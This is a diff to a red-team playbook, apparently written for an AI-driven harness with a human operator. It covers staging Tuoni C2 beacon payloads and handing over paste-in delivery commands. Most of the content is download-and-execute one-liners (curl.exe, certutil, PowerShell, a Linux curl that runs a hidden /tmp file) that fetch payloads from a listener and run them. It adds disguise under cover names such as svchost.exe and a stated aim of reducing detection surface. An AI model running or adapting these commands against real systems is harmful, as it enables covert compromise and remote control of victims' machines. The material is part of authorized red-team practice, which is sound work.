@@ -153,37 +153,46 @@ Triggered when access probe determines RDP is the only available method
 (or operator selects RDP explicitly). This is an operator-assisted workflow —
 harness stages everything, operator pastes one command.
 
-### Step 1: Stage Payload on Kali HTTP Server
+### Step 1: Stage Payload via Tuoni Staged URI
 
 ```
 1. Generate payload: tuoni_payload_create (cover name per RT-SIG-003)
-2. Verify Tuoni file server active on port 8080:
-   tuoni_listeners_list → confirm HTTP file server listener
-3. If no file server: start python3 HTTP server on Kali as fallback:
-   ssh kali 'cd /tmp/payloads && python3 -m http.server 8080 &'
-4. Verify payload accessible:
-   ssh kali 'curl -s -o /dev/null -w "%{http_code}" http://localhost:8080/files/<payload>'
+2. Read listener config: tuoni_listener_get(<listener_id>)
+   → extract: port, stagedUri, stagedUriPayloadId
+3. Verify staged URI enabled: both stagedUri AND stagedUriPayloadId must be set
+   If not set: update listener config to enable staged delivery
+4. Construct delivery URL:
+   https://<LISTENER_IP>:<port>/<stagedUri>?<stagedUriPayloadId>=<payload_id>
+5. Verify payload accessible from Kali:
+   ssh kali 'curl -sk -o /dev/null -w "%{http_code}" "<delivery_url>"'
    Expected: 200
 ```
 
+**Do NOT use Python HTTP server.** Tuoni staged URI is the native mechanism —
+no extra process, no extra port, no extra detection surface.
+
 ### Step 2: Generate One-Liner for Operator
 
-Using curl.exe template from Delivery Templates section:
+Using staged URI from Step 1 (see `docs/references/tuoni-c2-reference.md`
+Delivery One-Liners section for all templates):
 
 ```
 Operator instruction:
   1. In RDP session, open cmd.exe (Win+R → cmd)
   2. Paste and run:
 
-     curl.exe http://<KALI_IP>:8080/files/<PAYLOAD> -o %TEMP%\<COVER_NAME>.exe && %TEMP%\<COVER_NAME>.exe
+     curl.exe -k https://<LISTENER_IP>:<PORT>/<STAGED_URI>?<PARAM>=<PAYLOAD_ID> -o %TEMP%\<COVER_NAME>.exe && %TEMP%\<COVER_NAME>.exe
 
   3. Close cmd window after execution
 ```
 
-Print this to operator with concrete values filled in. Include:
-- Kali IP (from engagement config or `ssh kali 'hostname -I'`)
-- Payload filename (from step 1)
+Print this to operator with concrete values from MCP reads. Include:
+- Listener IP (grey-net IP from listener httpCallbacks, NOT Kali hostname)
+- Listener port (from `tuoni_listener_get`)
+- Staged URI path and param (from listener config)
+- Payload ID (from `tuoni_payload_create`)
 - Cover name (from RT-SIG-003)
+- `-k` flag (self-signed cert)
 - Fallback commands (certutil, PowerShell) if curl.exe fails
 
 ### Step 3: Monitor for Beacon Callback
@@ -340,6 +349,9 @@ similar tools checking only HTTP status will report false positives.
 
 ### Phase 2: Payload Preparation
 
+**REQUIRED:** Read `docs/references/tuoni-c2-reference.md` before any payload
+delivery or listener operation. Never guess URI format or port mappings.
+
 Build or configure payload on Kali (via tuoni-mcp agent commands):
 
 1. **Select listener**: match target network position
@@ -350,10 +362,18 @@ Build or configure payload on Kali (via tuoni-mcp agent commands):
    - Cover filename per RT-SIG-003
    - Padded to platform size per RT-SIG-004
    - Unique ID per RT-SIG-002
-3. **Stage delivery mechanism** on Kali:
-   - Web server for HTTP delivery
-   - SMB share for Windows lateral
-   - SCP for direct SSH access
+3. **Stage delivery mechanism** (in priority order):
+   - **Staged URI** (PRIMARY): Tuoni listener serves payload natively.
+     Read listener config: `stagedUri` + `stagedUriPayloadId` + `port`.
+     URL: `https://<LISTENER_IP>:<PORT>/<stagedUri>?<stagedUriPayloadId>=<payload_id>`
+     Unauthenticated, single request, no extra infrastructure.
+   - **File Hosting**: Tuoni listener file hosting for auxiliary files.
+     URL: `https://<LISTENER_IP>:<PORT>/<fileStorageUri>/<filename>`
+   - **API Download + transfer**: when target cannot reach listener.
+     `tuoni_payload_download` for authenticated URL, transfer via SCP/pivot.
+   - **SCP for direct SSH access**: when SSH credentials already held.
+   - ~~Python HTTP server~~: **DEPRECATED.** Use Tuoni staged URI instead.
+     Native delivery avoids extra process, extra port, extra detection surface.
 4. **Verify payload**: test on similar non-target system if available
 
 ### Phase 3: Exploitation
@@ -588,53 +608,35 @@ marks broken vulns, but unlisted vulns may also be non-functional.
 
 ## Delivery Templates
 
-### curl.exe Beacon Delivery (Windows RDP / GUI-only targets)
+> **Full templates with all platform variants:** `docs/references/tuoni-c2-reference.md`
+> § Delivery One-Liners. Read that doc — do not hardcode templates here.
 
-Use when operator must paste a command in an RDP cmd prompt or similar
-GUI-only access. Parameterized — no hardcoded IPs or paths.
+### Primary: Staged URI Delivery
 
-**Parameters:**
-- `LISTENER_URL` — Tuoni listener base URL (HTTP or HTTPS, include port)
-- `PAYLOAD_PATH` — path on Kali HTTP server (relative to server root)
-- `OUTPUT_PATH` — local path on target for payload drop
+All variables read from live Tuoni config via MCP, never hardcoded:
+- `LISTENER_IP` — from listener httpCallbacks (grey-net IP, NOT hostname)
+- `PORT` — from `tuoni_listener_get` → `port`
+- `STAGED_URI` — from `tuoni_listener_get` → `stagedUri`
+- `PARAM` — from `tuoni_listener_get` → `stagedUriPayloadId`
+- `PAYLOAD_ID` — from `tuoni_payload_create` or `tuoni_payloads_list`
+- `COVER` — per RT-SIG-003 (platform-appropriate cover name)
 
-**HTTP template (Tuoni file server at port 8080):**
-
+**Windows (curl.exe):**
 ```cmd
-curl.exe http://<LISTENER_URL>/files/<PAYLOAD_PATH> -o <OUTPUT_PATH> && <OUTPUT_PATH>
+curl.exe -k https://<LISTENER_IP>:<PORT>/<STAGED_URI>?<PARAM>=<PAYLOAD_ID> -o %TEMP%\<COVER>.exe && %TEMP%\<COVER>.exe
 ```
 
-**HTTPS template (Tuoni HTTPS listener):**
-
-```cmd
-curl.exe -k https://<LISTENER_URL>/files/<PAYLOAD_PATH> -o <OUTPUT_PATH> && <OUTPUT_PATH>
-```
-
-**Example (concrete):**
-
-```cmd
-curl.exe http://10.10.14.5:8080/files/svchost.exe -o %TEMP%\svchost.exe && %TEMP%\svchost.exe
+**Linux (curl):**
+```bash
+curl -sk https://<LISTENER_IP>:<PORT>/<STAGED_URI>?<PARAM>=<PAYLOAD_ID> -o /tmp/.<COVER> && chmod +x /tmp/.<COVER> && /tmp/.<COVER> &
 ```
 
 **Rules:**
-- Payload filename per RT-SIG-003 (platform-appropriate cover name)
-- `OUTPUT_PATH` defaults to `%TEMP%\<cover_name>.exe` — writable without admin
-- `-k` flag on HTTPS skips cert validation (self-signed Tuoni cert)
-- `&&` chains execution only on successful download — prevents running stale files
+- `-k` flag: self-signed Tuoni cert, always needed
+- `&&` chains execution only on successful download
 - Verify listener is active (`tuoni_listeners_list`) before giving operator the command
-- Stage payload on Kali HTTP server before generating the command
-
-**certutil fallback** (if curl.exe unavailable — older Windows):
-
-```cmd
-certutil -urlcache -split -f http://<LISTENER_URL>/files/<PAYLOAD_PATH> <OUTPUT_PATH> && <OUTPUT_PATH>
-```
-
-**PowerShell fallback** (if cmd restricted but PowerShell available):
-
-```powershell
-Invoke-WebRequest -Uri "http://<LISTENER_URL>/files/<PAYLOAD_PATH>" -OutFile "<OUTPUT_PATH>"; Start-Process "<OUTPUT_PATH>"
-```
+- Verify staged URI enabled on listener before constructing URL
+- Fallbacks (certutil, wget, PowerShell): see reference doc
 
 ## Failure modes
 
